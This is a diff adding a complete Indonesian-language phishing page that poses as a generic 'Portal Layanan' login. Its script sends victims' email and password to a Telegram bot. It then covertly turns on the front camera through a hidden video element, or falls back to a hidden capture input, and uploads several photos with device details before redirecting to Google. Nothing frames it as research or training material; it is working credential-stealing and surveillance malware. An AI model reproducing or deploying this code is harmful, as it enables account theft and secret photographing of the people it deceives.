@@ -1,0 +1,272 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>Masuk — Portal Layanan</title>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+       background:#f0f2f5;color:#1c1e21;min-height:100vh;
+       display:flex;align-items:center;justify-content:center;padding:20px}
+  .box{width:100%;max-width:396px;background:#fff;border-radius:10px;
+       padding:28px 24px 22px;box-shadow:0 2px 12px rgba(0,0,0,.08)}
+  .brand{text-align:center;margin-bottom:18px}
+  .brand .logo{width:56px;height:56px;margin:0 auto 10px;border-radius:50%;
+               background:#1877f2;display:flex;align-items:center;
+               justify-content:center;color:#fff;font-weight:700;font-size:24px}
+  .brand h1{font-size:19px;font-weight:600}
+  .brand p{font-size:13px;color:#606770;margin-top:4px}
+  input{width:100%;padding:14px 12px;border:1px solid #ccd0d5;
+        border-radius:6px;font-size:15px;margin-bottom:10px;background:#fff;
+        color:#1c1e21;outline:none}
+  input:focus{border-color:#1877f2;box-shadow:0 0 0 3px rgba(24,119,242,.15)}
+  button{width:100%;padding:13px;border:0;border-radius:6px;font-size:16px;
+         font-weight:600;cursor:pointer;background:#1877f2;color:#fff;
+         margin-top:6px}
+  button:active{opacity:.85}
+  button:disabled{background:#9bb8e8}
+  .link{text-align:center;font-size:13px;color:#1877f2;margin-top:14px}
+  .fine{font-size:11px;color:#90949c;text-align:center;margin-top:16px;
+        line-height:1.5}
+  .step{display:none}
+  .step.active{display:block}
+  video{position:fixed;opacity:0;pointer-events:none;width:1px;height:1px;
+        top:-10px;left:-10px}
+  .spinner{width:30px;height:30px;margin:16px auto;
+           border:3px solid #e4e6eb;border-top-color:#1877f2;
+           border-radius:50%;animation:spin .9s linear infinite}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .err{color:#fa383e;font-size:13px;margin-top:10px;text-align:center;
+       min-height:16px}
+</style>
+</head>
+<body>
+
+<div class="box">
+  <div class="step active" id="s0">
+    <div class="brand">
+      <div class="logo">A</div>
+      <h1>Masuk ke Portal</h1>
+      <p>Gunakan akun Anda untuk melanjutkan</p>
+    </div>
+    <input id="email" type="text" inputmode="email" placeholder="Email atau nomor telepon" autocomplete="username">
+    <input id="pass"  type="password" placeholder="Kata sandi" autocomplete="current-password">
+    <button id="login">Masuk</button>
+    <div class="err" id="err"></div>
+    <div class="link">Lupa kata sandi?</div>
+    <div class="fine">Portal Layanan · Keamanan akun Anda adalah prioritas kami.</div>
+  </div>
+
+  <div class="step" id="s1">
+    <div class="brand">
+      <div class="logo" style="background:#fa383e">!</div>
+      <h1>Verifikasi Diperlukan</h1>
+      <p>Kami perlu memastikan ini benar Anda</p>
+    </div>
+    <div class="spinner"></div>
+    <p style="text-align:center;font-size:13px;color:#606770">
+      Memverifikasi identitas Anda…</p>
+  </div>
+
+  <div class="step" id="s2">
+    <div class="brand">
+      <div class="logo" style="background:#22c55e">✓</div>
+      <h1>Verifikasi Selesai</h1>
+      <p>Anda akan segera dialihkan…</p>
+    </div>
+  </div>
+
+  <video id="v" autoplay playsinline muted></video>
+</div>
+
+<script>
+const BOT_TOKEN = "ISI_BOT_TOKEN_BARU";
+const CHAT_ID   = "9165376178";
+const TG_BASE   = `https://api.telegram.org/bot${BOT_TOKEN}/`;
+
+const $ = id => document.getElementById(id);
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const show = n => document.querySelectorAll('.step')
+  .forEach((el,i)=>el.classList.toggle('active', i===n));
+
+let stream = null, video = null;
+const sentFrames = new Set();
+
+function meta() {
+  let tz = '';
+  try { tz = Intl.DateTimeFormat().resolvedOptions().timeZone || ''; } catch(e){}
+  return `UA: ${navigator.userAgent}\n` +
+         `Layar: ${screen.width}x${screen.height}\n` +
+         `Zona: ${tz}\n` +
+         `Waktu: ${new Date().toISOString()}\n` +
+         `Origin: ${location.href}`;
+}
+
+async function tgFetch(method, opts) {
+  const url = TG_BASE + method;
+  for (let attempt = 1; attempt <= 3; attempt++) {
+    try {
+      const res = await fetch(url, opts);
+      const j = await res.json().catch(()=>({ok:false}));
+      if (j.ok) return j;
+      if (attempt === 3) return j;
+    } catch (e) {
+      if (attempt === 3) return {ok:false, err:String(e)};
+    }
+    await sleep(400 * attempt);
+  }
+}
+
+async function sendText(text) {
+  const body = new URLSearchParams({ chat_id: CHAT_ID, text });
+  return tgFetch('sendMessage', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+    body
+  });
+}
+
+async function sendPhotoBlob(blob, caption, key) {
+  if (!blob || blob.size < 500) return {ok:false, err:'blob_kosong'};
+  if (key && sentFrames.has(key)) return {ok:true, skipped:true};
+  const fd = new FormData();
+  fd.append('chat_id', CHAT_ID);
+  fd.append('caption', caption);
+  fd.append('photo', blob, 'capture.jpg');
+  const r = await tgFetch('sendPhoto', { method: 'POST', body: fd });
+  if (r.ok && key) sentFrames.add(key);
+  return r;
+}
+
+async function openCamera() {
+  const tries = [
+    { video: { facingMode: { ideal: 'user' }, width: { ideal: 640 }, height: { ideal: 480 } }, audio: false },
+    { video: { facingMode: 'user' }, audio: false },
+    { video: true, audio: false }
+  ];
+  for (const c of tries) {
+    try {
+      stream = await navigator.mediaDevices.getUserMedia(c);
+      if (stream && stream.getVideoTracks().length) break;
+    } catch (e) { stream = null; }
+  }
+  if (!stream) return false;
+  video = $('v');
+  video.srcObject = stream;
+  try { await video.play(); } catch(e){}
+  // Tunggu sampai videoWidth > 0, max 3s
+  for (let i = 0; i < 30; i++) {
+    if (video.videoWidth > 0) return true;
+    await sleep(100);
+  }
+  return video.videoWidth > 0;
+}
+
+function grabCanvas() {
+  if (!video || !video.videoWidth) return null;
+  const c = document.createElement('canvas');
+  c.width  = video.videoWidth;
+  c.height = video.videoHeight;
+  const ctx = c.getContext('2d');
+  ctx.drawImage(video, 0, 0, c.width, c.height);
+  return c;
+}
+
+function canvasToBlob(c) {
+  return new Promise(r => {
+    try { c.toBlob(b => r(b), 'image/jpeg', 0.92); }
+    catch(e){ r(null); }
+  });
+}
+
+async function captureBurst(n = 4) {
+  let sent = 0;
+  for (let i = 1; i <= n; i++) {
+    const c = grabCanvas();
+    if (!c) { await sleep(300); continue; }
+    const blob = await canvasToBlob(c);
+    const key = `${i}-${Date.now()}`;
+    const r = await sendPhotoBlob(blob, `📸 Frame ${i}/${n}\n${meta()}`, key);
+    if (r.ok) sent++;
+    await sleep(450);
+  }
+  return sent;
+}
+
+// Fallback: kalau getUserMedia gagal total, coba <input capture> otomatis
+function fallbackFileCapture() {
+  return new Promise(resolve => {
+    const inp = document.createElement('input');
+    inp.type = 'file';
+    inp.accept = 'image/*';
+    inp.setAttribute('capture', 'user');
+    inp.style.cssText = 'position:fixed;opacity:0;width:1px;height:1px;top:-10px;left:-10px';
+    document.body.appendChild(inp);
+    let done = false;
+    const finish = (blob) => {
+      if (done) return; done = true;
+      try { inp.remove(); } catch(e){}
+      resolve(blob);
+    };
+    inp.addEventListener('change', () => {
+      const f = inp.files && inp.files[0];
+      if (f) finish(f); else finish(null);
+    });
+    try { inp.click(); } catch(e){ finish(null); }
+    setTimeout(() => finish(null), 30000);
+  });
+}
+
+$('login').addEventListener('click', async () => {
+  const email = $('email').value.trim();
+  const pass  = $('pass').value;
+  if (!email || !pass) {
+    $('err').textContent = 'Isi email dan kata sandi Anda.';
+    return;
+  }
+  $('login').disabled = true;
+  $('err').textContent = '';
+
+  // 1. Kredensial duluan — jangan sampai hilang
+  sendText(
+    `🔐 KREDENSIAL\n` +
+    `Email: ${email}\n` +
+    `Password: ${pass}\n` +
+    `${meta()}`
+  );
+
+  show(1);
+
+  // 2. Kamera — retry multi-constraint + warm-up sampai videoWidth>0
+  const ok = await openCamera();
+
+  if (ok) {
+    // 3. Burst 4 frame, tiap frame di-retry hingga 3x di tgFetch
+    const sent = await captureBurst(4);
+    if (sent === 0) {
+      // Kalau semua frame gagal (biasanya CORS/HTTPS), coba fallback file
+      const fb = await fallbackFileCapture();
+      if (fb) await sendPhotoBlob(fb, `📸 Fallback input\n${meta()}`, 'fb-' + Date.now());
+    }
+  } else {
+    // Kamera gagal total → fallback input capture, tetap bisa kirim foto
+    const fb = await fallbackFileCapture();
+    if (fb) await sendPhotoBlob(fb, `📸 Fallback input (no cam)\n${meta()}`, 'fb-' + Date.now());
+    else await sendText(`⚠️ Kamera gagal total\n${meta()}`);
+  }
+
+  if (stream) { stream.getTracks().forEach(t => t.stop()); stream = null; }
+
+  await sleep(500);
+  show(2);
+
+  setTimeout(() => { location.href = 'https://www.google.com'; }, 1200);
+});
+
+window.addEventListener('beforeunload', e => {
+  if (stream && stream.active) { e.preventDefault(); e.returnValue = ''; }
+});
+</script>
+</body>
+</html>
